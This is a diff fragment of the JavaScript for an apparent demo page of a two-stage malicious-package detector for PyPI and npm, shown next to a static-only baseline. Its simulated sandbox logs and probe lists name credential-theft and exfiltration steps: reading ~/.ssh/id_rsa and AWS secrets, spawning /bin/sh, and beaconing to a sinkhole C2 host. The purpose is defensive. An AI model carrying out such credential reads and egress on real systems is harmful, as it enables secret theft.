+        const p = freq[k] / str.length;
+        h -= p * Math.log2(p);
+      }
+      // Normalize roughly against 6.0 bits/char max typical for base64/high-entropy strings
+      return Math.min(1, h / 6.0);
+    }
+
+    function computeAstEntropy(code, hasObfEval) {
+      const literals = code.match(/(["'`])(?:\\.|(?!\1).){20,}\1/g) || [];
+      let maxH = 0;
+      for (const lit of literals) {
+        const inner = lit.slice(1, -1);
+        maxH = Math.max(maxH, shannonEntropy(inner));
+      }
+      // Combine string literal entropy with dynamic dispatch indicator
+      const score = hasObfEval ? Math.min(1, maxH * 0.75 + 0.30) : maxH * 0.85;
+      return Number(score.toFixed(2));
+    }
+
+    function analyzeStage1(code, eco) {
+      const ruleSet = RULES[eco] || RULES.pypi;
+      const staticCaps = [];
+      const indicators = {};
+      for (const [cap, regex] of Object.entries(ruleSet)) {
+        const matches = [...new Set((code.match(regex) || []).map(m => m.trim()))];
+        if (matches.length > 0) {
+          staticCaps.push(cap);
+          indicators[cap] = matches;
+        }
+      }
+      const hasObf = staticCaps.includes("OBF_EVAL");
+      const hAst = computeAstEntropy(code, hasObf);
+      const hitsCrit = staticCaps.some(c => ESCALATE_CAPS.has(c));
+      const escalate = hitsCrit || hAst >= state.tauH;
+
+      const probes = [];
+      if (staticCaps.includes("NET_EGRESS") || hAst >= state.tauH) probes.push("connect", "sendto", "dns_query");
+      if (staticCaps.includes("PROC_EXEC") || hasObf) probes.push("execve", "fork");
+      if (staticCaps.includes("CRED_PATH") || staticCaps.includes("ENV_READ")) probes.push("openat(~/.ssh, .aws, .npmrc)");
+      if (probes.length === 0) probes.push("none");
+
+      return { staticCaps, indicators, hAst, escalate, probes };
+    }
+
+    function getDynamicInputs() {
+      const dynCaps = Array.from(document.querySelectorAll(".dyn-cap:checked")).map(cb => cb.value);
+      const sdns = document.getElementById("dyn-sdns").checked ? 1 : 0;
+      const rchain = document.getElementById("dyn-rchain").checked ? 1 : 0;
+      const canary = document.getElementById("cetwp-canary").checked ? 1 : 0;
+      const warp = document.getElementById("cetwp-warp").checked ? 1 : 0;
+      const diff = document.getElementById("cetwp-diff").checked ? 1 : 0;
+      return { dynCaps, sdns, rchain, canary, warp, diff };
+    }
+
+    function buildSyscallLog(dyn, escalated) {
+      const { dynCaps, sdns, rchain, canary, warp, diff } = dyn;
+      if (!escalated) return "[fast-pass] Docker sandbox skipped — clean Stage 1 contract (H_AST < τ_H).";
+      const lines = ["[docker] Run A (clean baseline container, timeout=15s)"];
+      if (diff) lines.push("[run-a] Package stayed DORMANT (possible sleep/env evasion).");
+      if (canary || warp) {
+        lines.push(`[ce-twp] Run B (canary=${canary ? "ON" : "OFF"}, time_warp=${warp ? "ON" : "OFF"})`);
+        if (canary) lines.push("[ce-twp] Seeded synthetic AWS_SECRET_ACCESS_KEY, NPM_TOKEN, decoy ~/.ssh/id_rsa");
+        if (warp) lines.push("[ce-twp] Fast-forwarded sleep()/setTimeout()/Date.now() clock hooks");
+      }
+      if (dynCaps.includes("ENV_READ")) lines.push("[strace] getenv(\"AWS_SECRET_ACCESS_KEY\") -> [CANARY_TOKEN]");
+      if (dynCaps.includes("CRED_PATH")) lines.push("[strace] openat(AT_FDCWD, \"~/.ssh/id_rsa\", O_RDONLY) = 3");
+      if (dynCaps.includes("PROC_EXEC")) lines.push("[strace] execve(\"/bin/sh\", [\"sh\", \"-c\", \"...\"], envp) = 0");
+      if (dynCaps.includes("NET_EGRESS")) lines.push("[strace] connect(4, {sin_addr=\"198.51.100.42\", sin_port=443})");
+      if (sdns) lines.push("[dns-sinkhole] INTERCEPTED query: c2-sink.invalid -> synthetic NX/127.0.0.1");
+      if (rchain) lines.push("[chain-detector] ALERT: CRED_PATH/ENV_READ -> NET_EGRESS inside same PID tree");
+      if (diff) lines.push("[ce-twp] EVASION CONFIRMED: malicious activity fired ONLY in Run B (E_evade = 1.00)!");
+      if (dynCaps.length === 0 && !sdns && !rchain && !diff) lines.push("[strace] Install completed with no sensitive syscall events.");
+      lines.push("[docker] Ephemeral containers & overlayfs destroyed.");
+      return lines.join("\n");
+    }
+
+    function computeAndRender() {
+      const pkg = document.getElementById("pkg-name").value.trim() || "unnamed-pkg";
+      const eco = document.getElementById("eco-select").value;
+      const code = document.getElementById("code-input").value;
+
+      const s1 = analyzeStage1(code, eco);
+      const dyn = getDynamicInputs();
+
+      // Silent caps = C_dyn \ C_static
+      const silentCaps = dyn.dynCaps.filter(c => !s1.staticCaps.includes(c));
+      const divRatio = s1.escalate ? (silentCaps.length / Math.max(1, dyn.dynCaps.length)) : 0;
+      const eEvade = s1.escalate && dyn.diff ? ((dyn.canary || dyn.warp) ? 1.0 : 0.7) : 0.0;
+      const deltaScore = s1.escalate
+        ? Number((divRatio + state.alpha * dyn.sdns + state.beta * dyn.rchain + state.gamma * eEvade).toFixed(2))
+        : 0;
+
+      // GuardDog baseline verdict (static-only)
+      let gdVerdict = "BENIGN";
+      let gdReason = "No critical static rules triggered.";
+      if (s1.staticCaps.includes("CRED_PATH") || (s1.staticCaps.includes("PROC_EXEC") && s1.staticCaps.includes("NET_EGRESS"))) {
+        gdVerdict = "MALICIOUS / WARN";
+        gdReason = `Flagged static APIs (${s1.staticCaps.join(", ")}). Cannot confirm intent without runtime.`;
+      } else if (s1.staticCaps.includes("OBF_EVAL")) {
+        gdVerdict = "SUSPICIOUS (BLIND)";
+        gdReason = "Sees eval/base64, but cannot inspect decoded payload dynamically.";
+      }
+
+      // AG-SRC verdict
+      let agVerdict = "FAST-PASS BENIGN";
+      let agReason = "Clean contract; skipped Docker sandbox for low latency.";
+      let agColor = "emerald";
+      if (s1.escalate) {
+        if (deltaScore >= state.tauD || (dyn.sdns === 1 && dyn.rchain === 1)) {
+          agVerdict = "MALICIOUS";
+          agReason = `Δ=${deltaScore.toFixed(2)} ≥ ${state.tauD.toFixed(2)} (${silentCaps.length} silent cap${silentCaps.length === 1 ? "" : "s"}${dyn.sdns ? ", DNS beacon" : ""}${dyn.rchain ? ", exfil chain" : ""}).`;
+          agColor = "rose";
+        } else {
+          agVerdict = "CLEARED BENIGN";
+          agReason = `Escalated & verified: Δ=${deltaScore.toFixed(2)} < ${state.tauD.toFixed(2)}. Declared capabilities matched runtime.`;
+          agColor = "sky";
+        }
+      }
+
+      const estLatency = s1.escalate ? (0.14 + 2.85 + silentCaps.length * 0.12).toFixed(2) + "s" : "0.11s";
+
+      // Update badges
+      const capsBox = document.getElementById("static-caps-badges");
+      capsBox.innerHTML = s1.staticCaps.length
+        ? s1.staticCaps.map(c => `<span class="px-2 py-0.5 rounded font-mono text-[10px] border border-sky-400/35 bg-sky-500/15 text-sky-200">${c}</span>`).join("")
+        : `<span class="text-[11px] text-emerald-300 font-medium">No critical static capabilities detected</span>`;
+
+      const gateBadge = document.getElementById("stage2-gate-badge");
+      if (s1.escalate) {
+        gateBadge.textContent = "ESCALATED → DOCKER";
+        gateBadge.className = "text-[11px] font-semibold px-2 py-0.5 rounded-full bg-amber-500/15 text-amber-300 border border-amber-400/30";
+      } else {
+        gateBadge.textContent = "FAST-PASS (SKIPPED)";
+        gateBadge.className = "text-[11px] font-semibold px-2 py-0.5 rounded-full bg-emerald-500/15 text-emerald-300 border border-emerald-400/30";
+      }
+
+      // Verdict cards
+      const gdEl = document.getElementById("verdict-guarddog");
+      gdEl.textContent = gdVerdict;
+      gdEl.className = "text-sm font-bold " + (gdVerdict.includes("MALICIOUS") ? "text-rose-300" : gdVerdict.includes("SUSPICIOUS") ? "text-amber-300" : "text-emerald-300");
+      document.getElementById("reason-guarddog").textContent = gdReason;
+
+      const agCard = document.getElementById("agsrc-verdict-card");
+      const agEl = document.getElementById("verdict-agsrc");
+      agEl.textContent = agVerdict;
+      agEl.className = `text-sm font-bold text-${agColor}-300`;
+      agCard.className = `rounded-xl bg-brand-card border border-${agColor}-400/50 p-3.5 space-y-1.5`;
+      document.getElementById("reason-agsrc").textContent = agReason;
+
+      // Metrics
+      document.getElementById("delta-score-value").textContent = deltaScore.toFixed(2);
+      document.getElementById("metric-entropy").textContent = s1.hAst.toFixed(2);
+      document.getElementById("metric-silent").textContent = s1.escalate ? silentCaps.length : 0;
+      document.getElementById("metric-evade").textContent = eEvade.toFixed(2);
+      document.getElementById("evade-index-badge").textContent = `E_evade = ${eEvade.toFixed(2)}`;
+      document.getElementById("metric-latency").textContent = estLatency;
+
+      // Progress bar (scale 0..2.5)
+      const pct = Math.min(100, (deltaScore / 2.5) * 100);
+      const markerPct = Math.min(98, (state.tauD / 2.5) * 100);
+      document.getElementById("delta-bar").style.width = `${pct}%`;
+      document.getElementById("delta-threshold-marker").style.left = `${markerPct}%`;
+
+      // Syscall log
+      document.getElementById("syscall-log").textContent = buildSyscallLog(dyn, s1.escalate);
+      document.getElementById("escalation-explanation").textContent = state.activeNote || "";
+
+      // JSON contract
+      const contractObj = {
+        schema: "AG-SRC/v1.0",
+        package: pkg,
+        ecosystem: eco,
+        stage1_static: {
+          C_static: s1.staticCaps,
+          H_AST: s1.hAst,
+          indicators: s1.indicators
+        },
+        routing: {
+          escalate_to_sandbox: s1.escalate,
+          probe_directives: s1.probes,
+          tau_H: state.tauH
+        },
+        stage2_reconciliation: s1.escalate ? {
+          C_dyn: dyn.dynCaps,
+          silent_escalations: silentCaps,
+          S_dns: dyn.sdns,
+          R_chain: dyn.rchain,
+          ce_twp: {
+            canary_seeded: Boolean(dyn.canary),
+            time_warp: Boolean(dyn.warp),
+            fired_only_in_run_b: Boolean(dyn.diff),
+            E_evade: eEvade
+          },
+          delta_total: deltaScore,
+          tau_delta: state.tauD,
+          verdict: agVerdict
+        } : { status: "fast_pass_skipped" }
+      };
+      document.getElementById("json-contract").textContent = JSON.stringify(contractObj, null, 2);
+
+      // Update chart
+      updateChart(s1.staticCaps.length, s1.escalate ? dyn.dynCaps.length : 0, s1.escalate ? silentCaps.length : 0, Number((eEvade * 3).toFixed(2)));
+
+      state.lastResult = {
+        package: pkg,
+        eco,
+        staticCaps: s1.staticCaps.join(", ") || "—",
+        hAst: s1.hAst.toFixed(2),
+        escalated: s1.escalate ? "Yes" : "No",
+        eEvade: eEvade.toFixed(2),
+        delta: deltaScore.toFixed(2),
+        gdVerdict,
+        agVerdict,
+        latency: estLatency
+      };
+    }
+
+    function updateChart(staticCount, dynCount, silentCount, evadeBar) {
+      const ctx = document.getElementById("divChart").getContext("2d");
+      if (!divChart) {
+        divChart = new Chart(ctx, {
+          type: "bar",
+          data: {
+            labels: ["Static", "Runtime", "Silent", "CE-TWP"],
+            datasets: [{
+              label: "Signal Strength",
+              data: [staticCount, dynCount, silentCount, evadeBar],
+              backgroundColor: ["rgba(56,189,248,0.75)", "rgba(45,212,191,0.75)", "rgba(244,63,94,0.8)", "rgba(167,139,250,0.85)"],
+              borderColor: ["#38bdf8", "#2dd4bf", "#f43f5e", "#a78bfa"],
+              borderWidth: 1,
+              borderRadius: 6
+            }]
+          },
+          options: {
+            responsive: true,
+            maintainAspectRatio: false,
+            plugins: {
+              legend: { display: false }
+            },
+            scales: {
+              y: {
+                beginAtZero: true,
+                suggestedMax: 5,
+                ticks: { stepSize: 1, color: "#94a3b8", font: { size: 11 } },
+                grid: { color: "rgba(148,163,184,0.12)" }
+              },
+              x: {
+                ticks: { color: "#cbd5e1", font: { size: 11 } },
+                grid: { display: false }
+              }
+            }
+          }
+        });
+      } else {
+        divChart.data.datasets[0].data = [staticCount, dynCount, silentCount, evadeBar];
+        divChart.update();
+      }
+    }
+
+    function loadPreset(key) {
+      const p = PRESETS[key];
+      if (!p) return;
+      document.getElementById("pkg-name").value = p.name;
+      document.getElementById("eco-select").value = p.eco;
+      document.getElementById("code-input").value = p.code;
+      document.querySelectorAll(".dyn-cap").forEach(cb => {
+        cb.checked = p.dyn.includes(cb.value);
+      });
+      document.getElementById("dyn-sdns").checked = p.sdns;
+      document.getElementById("dyn-rchain").checked = p.rchain;
+      document.getElementById("cetwp-canary").checked = Boolean(p.canary);
+      document.getElementById("cetwp-warp").checked = Boolean(p.warp);
+      document.getElementById("cetwp-diff").checked = Boolean(p.diff);
+      state.activeNote = p.note;
+      computeAndRender();
+    }
+
+    function renderLogTable() {
+      const tbody = document.getElementById("log-tbody");
+      document.getElementById("log-count").textContent = state.logs.length;
+      if (state.logs.length === 0) {
+        tbody.innerHTML = `<tr><td colspan="9" class="py-8 text-center text-slate-500">No packages logged yet. Click <strong>Run All 5 &amp; Log</strong> or <strong>Save to Session Log</strong> in the Workbench.</td></tr>`;
+        return;
+      }
+      tbody.innerHTML = state.logs.map(r => `
+        <tr class="hover:bg-slate-800/40">
+          <td class="py-2 pr-3 font-mono text-sky-200">${r.package}</td>
+          <td class="py-2 pr-3 uppercase text-slate-400">${r.eco}</td>
+          <td class="py-2 pr-3 font-mono text-[11px] text-slate-300">${r.staticCaps}</td>
+          <td class="py-2 pr-3 font-mono">${r.hAst}</td>
+          <td class="py-2 pr-3">${r.escalated}</td>
+          <td class="py-2 pr-3 font-mono text-violet-300">${r.eEvade || "0.00"}</td>
+          <td class="py-2 pr-3 font-mono font-semibold text-teal-300">${r.delta}</td>
+          <td class="py-2 pr-3 text-slate-300">${r.gdVerdict}</td>
+          <td class="py-2 font-semibold ${r.agVerdict === 'MALICIOUS' ? 'text-rose-300' : r.agVerdict.includes('BENIGN') ? 'text-emerald-300' : 'text-sky-300'}">${r.agVerdict}</td>
+        </tr>
+      `).join("");
+    }
+
+    function copyText(text) {
+      if (navigator.clipboard && navigator.clipboard.writeText) {
+        navigator.clipboard.writeText(text).then(() => showToast("Contract JSON copied!")).catch(() => fallbackCopy(text));
+      } else {
+        fallbackCopy(text);
+      }
+    }
+    function fallbackCopy(text) {
+      const ta = document.createElement("textarea");
+      ta.value = text;
+      document.body.appendChild(ta);
+      ta.select();
+      try { document.execCommand("copy"); showToast("Contract JSON copied!"); } catch (_) {}
+      document.body.removeChild(ta);
+    }
+
+    function switchTab(name) {
+      ["workbench", "batch", "theory"].forEach(t => {
+        document.getElementById(`view-${t}`).classList.toggle("hidden", t !== name);
+        const btn = document.getElementById(`tab-${t}`);
+        if (t === name) {
+          btn.className = "tab-btn px-3 py-1.5 text-xs font-medium rounded-md bg-teal-500/20 text-teal-200 border border-teal-400/30 transition";
+        } else {
+          btn.className = "tab-btn px-3 py-1.5 text-xs font-medium rounded-md text-slate-400 hover:text-slate-200 transition";
+        }
+      });
+    }
+
+    // ---- Wire events ----
+    document.querySelectorAll(".tab-btn").forEach(btn => {
+      btn.addEventListener("click", () => switchTab(btn.dataset.tab));
+    });
+    document.querySelectorAll(".preset-btn").forEach(btn => {
+      btn.addEventListener("click", () => {
+        loadPreset(btn.dataset.preset);
+        showToast(`Loaded ${PRESETS[btn.dataset.preset].name}`);
+      });
+    });
+
+    document.getElementById("btn-scan-stage1").addEventListener("click", () => {
+      state.activeNote = "Custom input evaluated by Stage 1 static heuristics + Stage 2 simulated telemetry.";
+      computeAndRender();
+      showToast("Contract regenerated");
+    });
+
+    ["code-input", "eco-select", "pkg-name"].forEach(id => {
+      document.getElementById(id).addEventListener("input", computeAndRender);
+    });
+    document.querySelectorAll(".dyn-cap, #dyn-sdns, #dyn-rchain, #cetwp-canary, #cetwp-warp, #cetwp-diff").forEach(el => {
+      el.addEventListener("change", computeAndRender);
+    });
+
+    function bindSlider(id, key, valId) {
+      const el = document.getElementById(id);
+      el.addEventListener("input", () => {
+        state[key] = parseFloat(el.value);
+        document.getElementById(valId).textContent = state[key].toFixed(2);
+        computeAndRender();
+      });
+    }
+    bindSlider("slider-tauH", "tauH", "val-tauH");
+    bindSlider("slider-tauD", "tauD", "val-tauD");
+    bindSlider("slider-alpha", "alpha", "val-alpha");
+    bindSlider("slider-beta", "beta", "val-beta");
+    bindSlider("slider-gamma", "gamma", "val-gamma");
+
+    document.getElementById("btn-reset-params").addEventListener("click", () => {
+      state.tauH = 0.55; state.tauD = 0.50; state.alpha = 0.45; state.beta = 0.55; state.gamma = 0.60;
+      document.getElementById("slider-tauH").value = 0.55; document.getElementById("val-tauH").textContent = "0.55";
+      document.getElementById("slider-tauD").value = 0.50; document.getElementById("val-tauD").textContent = "0.50";
+      document.getElementById("slider-alpha").value = 0.45; document.getElementById("val-alpha").textContent = "0.45";
+      document.getElementById("slider-beta").value = 0.55; document.getElementById("val-beta").textContent = "0.55";
+      document.getElementById("slider-gamma").value = 0.60; document.getElementById("val-gamma").textContent = "0.60";
+      computeAndRender();
+      showToast("Parameters reset");
+    });
+
+    document.getElementById("btn-save-log").addEventListener("click", () => {
+      if (state.lastResult) {
+        state.logs.unshift({ ...state.lastResult });
+        renderLogTable();
+        showToast(`Logged ${state.lastResult.package}`);
+      }
+    });
+
+    document.getElementById("btn-run-all").addEventListener("click", () => {
+      state.logs = [];
+      for (const k of ["pypi_malware", "npm_stealer", "pypi_hard_benign", "npm_clean", "pypi_sleeper"]) {
+        loadPreset(k);
+        state.logs.push({ ...state.lastResult });
+      }
+      renderLogTable();
+      switchTab("batch");
+      showToast("All 5 samples evaluated & logged!");
+    });
+
+    document.getElementById("btn-clear-log").addEventListener("click", () => {
+      state.logs = [];
+      renderLogTable();
+      showToast("Session log cleared");
+    });
+
+    document.getElementById("btn-copy-json").addEventListener("click", () => {
+      copyText(document.getElementById("json-contract").textContent);
+    });
+
+    document.getElementById("btn-download-json").addEventListener("click", () => {
+      const content = document.getElementById("json-contract").textContent;
+      const pkg = (document.getElementById("pkg-name").value.trim() || "package").replace(/[^a-zA-Z0-9._-]/g, "_");
+      const blob = new Blob([content], { type: "application/json" });
+      const a = document.createElement("a");
+      a.href = URL.createObjectURL(blob);
+      a.download = `ag_src_${pkg}.json`;
+      a.click();
+      URL.revokeObjectURL(a.href);
+    });
+
+    document.getElementById("btn-export-csv").addEventListener("click", () => {
+      if (state.logs.length === 0) { showToast("No rows to export"); return; }
+      const header = "package,ecosystem,static_caps,h_ast,escalated,e_evade,delta_total,guarddog_verdict,ag_src_verdict,est_latency\n";
+      const rows = state.logs.map(r => `"${r.package}",${r.eco},"${r.staticCaps}",${r.hAst},${r.escalated},${r.eEvade || "0.00"},${r.delta},"${r.gdVerdict}","${r.agVerdict}",${r.latency}`).join("\n");
+      const blob = new Blob([header + rows], { type: "text/csv" });
+      const a = document.createElement("a");
+      a.href = URL.createObjectURL(blob);
+      a.download = "ag_src_session_log.csv";
+      a.click();
+      URL.revokeObjectURL(a.href);
+    });
+
+    // Init
+    window.addEventListener("load", () => {
+      if (window.lucide) lucide.createIcons();
+      loadPreset("pypi_malware");
+    });
+  </script>
+</body>
+</html>
